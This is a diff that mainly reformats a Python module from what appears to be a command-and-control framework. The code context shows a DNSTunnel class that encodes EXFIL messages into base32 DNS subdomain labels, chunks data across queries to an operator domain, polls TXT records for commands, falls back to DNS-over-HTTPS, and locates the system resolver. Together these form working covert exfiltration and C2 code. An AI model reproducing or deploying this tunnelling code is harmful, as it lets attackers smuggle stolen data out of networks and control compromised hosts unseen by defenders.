@@ -31,9 +31,11 @@ Usage::
     command = tunnel.poll_commands()
     tunnel.exfiltrate(data=b"sensitive data here")
 """
+
 from __future__ import annotations
 
 import base64
+import contextlib
 import hashlib
 import json as _json
 import logging
@@ -41,13 +43,13 @@ import os
 import random
 import socket
 import struct
-import time
 import threading
-import urllib.request
+import time
 import urllib.error
+import urllib.request
 from typing import Any
 
-from c2.protocol import C2Protocol, C2Message, MessageType
+from c2.protocol import C2Message, C2Protocol, MessageType
 
 logger = logging.getLogger(__name__)
 
@@ -91,8 +93,7 @@ def _build_dns_query(domain: str, qtype: int = _QUERY_TYPE_TXT) -> bytes:
         encoded = label.encode("ascii")
         if len(encoded) > _MAX_LABEL_LENGTH:
             raise ValueError(
-                f"DNS label exceeds {_MAX_LABEL_LENGTH} bytes "
-                f"({len(encoded)}): {label!r:.40}"
+                f"DNS label exceeds {_MAX_LABEL_LENGTH} bytes ({len(encoded)}): {label!r:.40}"
             )
         qname += struct.pack("!B", len(encoded)) + encoded
     qname += b"\x00"  # root label
@@ -155,20 +156,22 @@ def _parse_dns_response(data: bytes) -> list[str]:
             if offset + 10 > len(data):
                 break
 
-            rtype = struct.unpack("!H", data[offset:offset + 2])[0]
-            rdlength = struct.unpack("!H", data[offset + 8:offset + 10])[0]
+            rtype = struct.unpack("!H", data[offset : offset + 2])[0]
+            rdlength = struct.unpack("!H", data[offset + 8 : offset + 10])[0]
             offset += 10
 
             if rtype == _QUERY_TYPE_TXT and offset + rdlength <= len(data):
                 # TXT record: first byte is length of text
-                rdata = data[offset:offset + rdlength]
+                rdata = data[offset : offset + rdlength]
                 txt_offset = 0
                 while txt_offset < len(rdata):
                     txt_len = rdata[txt_offset]
                     txt_offset += 1
                     if txt_offset + txt_len <= len(rdata):
                         txt_records.append(
-                            rdata[txt_offset:txt_offset + txt_len].decode("utf-8", errors="replace")
+                            rdata[txt_offset : txt_offset + txt_len].decode(
+                                "utf-8", errors="replace"
+                            )
                         )
                     txt_offset += txt_len
 
@@ -207,8 +210,7 @@ class DNSTunnel:
             lbl_len = len(label.encode("ascii"))
             if lbl_len > _MAX_LABEL_LENGTH:
                 raise ValueError(
-                    f"Domain label exceeds {_MAX_LABEL_LENGTH} bytes "
-                    f"({lbl_len}): {label!r:.40}"
+                    f"Domain label exceeds {_MAX_LABEL_LENGTH} bytes ({lbl_len}): {label!r:.40}"
                 )
         if len(self._domain) > _MAX_DOMAIN_LENGTH:
             raise ValueError(
@@ -254,11 +256,13 @@ class DNSTunnel:
 
         Large data is automatically chunked across multiple queries.
         """
-        encoded = self._protocol.encode(C2Message(
-            msg_type=MessageType.EXFIL,
-            agent_id=self._agent_id,
-            payload={"type": data_type, "data": base64.b64encode(data).decode()},
-        ))
+        encoded = self._protocol.encode(
+            C2Message(
+                msg_type=MessageType.EXFIL,
+                agent_id=self._agent_id,
+                payload={"type": data_type, "data": base64.b64encode(data).decode()},
+            )
+        )
 
         # Iteratively compute max chunk size: start with a rough estimate,
         # then refine once we know the actual chunk count (which affects
@@ -278,7 +282,7 @@ class DNSTunnel:
         for i, chunk in enumerate(chunks):
             chunk_encoded = _base32_encode(chunk)
             # Split into labels of max 63 chars
-            labels = [chunk_encoded[j:j + 60] for j in range(0, len(chunk_encoded), 60)]
+            labels = [chunk_encoded[j : j + 60] for j in range(0, len(chunk_encoded), 60)]
             subdomain = ".".join(labels)
             domain = f"{subdomain}.{i}.{len(chunks)}.{self._session_id}.{self._domain}"
 
@@ -380,10 +384,14 @@ class DNSTunnel:
         idx_digits = len(str(max(num_chunks - 1, 0)))
         total_digits = len(str(num_chunks))
         suffix_overhead = (
-            1 + idx_digits          # ".{i}"
-            + 1 + total_digits      # ".{total}"
-            + 1 + len(self._session_id)
-            + 1 + len(self._domain)
+            1
+            + idx_digits  # ".{i}"
+            + 1
+            + total_digits  # ".{total}"
+            + 1
+            + len(self._session_id)
+            + 1
+            + len(self._domain)
         )
         max_subdomain_len = _MAX_DOMAIN_LENGTH - suffix_overhead
         if max_subdomain_len < 10:
@@ -403,7 +411,7 @@ class DNSTunnel:
         data_str = _base32_encode(encoded)
 
         # Build DNS query domain
-        labels = [data_str[i:i + 60] for i in range(0, len(data_str), 60)]
+        labels = [data_str[i : i + 60] for i in range(0, len(data_str), 60)]
         subdomain = ".".join(labels)
         msg_type_char = msg.msg_type.value
         domain = f"{subdomain}.{msg_type_char}.{self._session_id}.{self._domain}"
@@ -430,7 +438,7 @@ class DNSTunnel:
 
         for i, chunk in enumerate(chunks):
             chunk_b32 = _base32_encode(chunk)
-            labels = [chunk_b32[j:j + 60] for j in range(0, len(chunk_b32), 60)]
+            labels = [chunk_b32[j : j + 60] for j in range(0, len(chunk_b32), 60)]
             subdomain = ".".join(labels)
             domain = f"{subdomain}.{i}.{len(chunks)}.{self._session_id}.{self._domain}"
 
@@ -459,10 +467,8 @@ class DNSTunnel:
             sock.sendto(packet, (nameserver, _DNS_PORT))
 
             # We don't really care about the response for exfil queries
-            try:
+            with contextlib.suppress(TimeoutError):
                 sock.recvfrom(4096)
-            except socket.timeout:
-                pass
 
             return True
 
@@ -556,8 +562,13 @@ class DNSTunnel:
 
                 return txt_records
 
-            except (urllib.error.URLError, urllib.error.HTTPError, OSError,
-                    ValueError, KeyError) as exc:
+            except (
+                urllib.error.URLError,
+                urllib.error.HTTPError,
+                OSError,
+                ValueError,
+                KeyError,
+            ) as exc:
                 logger.debug("DoH endpoint %s failed: %s", endpoint, exc)
                 continue
 
@@ -591,7 +602,7 @@ class DNSTunnel:
         """
         # 1) Linux / macOS — /etc/resolv.conf
         try:
-            with open("/etc/resolv.conf", "r") as f:
+            with open("/etc/resolv.conf") as f:
                 for line in f:
                     if line.strip().startswith("nameserver"):
                         parts = line.split()
@@ -605,16 +616,14 @@ class DNSTunnel:
             try:
                 import winreg  # type: ignore[import-untyped]
 
-                reg_path = (
-                    r"SYSTEM\CurrentControlSet\Services\Tcpip\Parameters"
-                )
+                reg_path = r"SYSTEM\CurrentControlSet\Services\Tcpip\Parameters"
                 with winreg.OpenKey(winreg.HKEY_LOCAL_MACHINE, reg_path) as key:
                     for value_name in ("NameServer", "DhcpNameServer"):
                         try:
                             val, _ = winreg.QueryValueEx(key, value_name)
                             if val:
                                 # May be space- or comma-separated; take first
-                                ns = val.replace(",", " ").split()[0]
+                                ns = str(val).replace(",", " ").split()[0]
                                 if ns:
                                     return ns
                         except OSError:
@@ -623,7 +632,5 @@ class DNSTunnel:
                 pass
 
         # 3) Absolute last resort
-        logger.warning(
-            "Could not determine system nameserver; falling back to 8.8.8.8"
-        )
+        logger.warning("Could not determine system nameserver; falling back to 8.8.8.8")
         return "8.8.8.8"
